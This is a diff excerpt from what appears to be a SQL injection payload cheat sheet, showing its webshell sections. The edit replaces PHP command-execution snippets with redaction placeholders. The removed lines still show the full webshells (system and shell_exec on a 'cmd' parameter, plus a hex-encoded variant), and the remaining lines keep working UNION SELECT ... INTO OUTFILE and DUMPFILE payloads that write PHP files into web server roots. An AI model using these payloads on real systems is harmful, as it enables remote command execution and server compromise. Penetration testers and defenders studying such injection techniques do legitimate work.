@@ -519,17 +519,17 @@ GRANT FILE ON *.* TO 'root'@'localhost'; FLUSH PRIVILEGES;#
 ### WEBSHELL - OUTFILE Method
 
 ```sql
-[...] UNION SELECT "<?php system($_GET['cmd']); ?>" into outfile "C:\\xampp\\htdocs\\backdoor.php"
+[...] UNION SELECT "[PHP_EXEC_SNIPPET_REDACTED]" into outfile "C:\\xampp\\htdocs\\backdoor.php"
 [...] UNION SELECT '' INTO OUTFILE '/var/www/html/x.php' FIELDS TERMINATED BY '<?php phpinfo();?>'
 [...] UNION SELECT 1,2,3,4,5,0x3c3f70687020706870696e666f28293b203f3e into outfile 'C:\\wamp\\www\\pwnd.php'-- -
-[...] union all select 1,2,3,4,"<?php echo shell_exec($_GET['cmd']);?>",6 into OUTFILE 'c:/inetpub/wwwroot/backdoor.php'
+[...] union all select 1,2,3,4,"[PHP_EXEC_SNIPPET_REDACTED]",6 into OUTFILE 'c:/inetpub/wwwroot/backdoor.php'
 ```
 
 ### WEBSHELL - DUMPFILE Method
 
 ```sql
 [...] UNION SELECT 0xPHP_PAYLOAD_IN_HEX, NULL, NULL INTO DUMPFILE 'C:/Program Files/EasyPHP-12.1/www/shell.php'
-[...] UNION SELECT 0x3c3f7068702073797374656d28245f4745545b2763275d293b203f3e INTO DUMPFILE '/var/www/html/images/shell.php';
+[...] UNION SELECT [PHP_EXEC_SNIPPET_HEX_REDACTED] INTO DUMPFILE '/var/www/html/images/shell.php';
 ```
 
 ### COMMAND - UDF Library
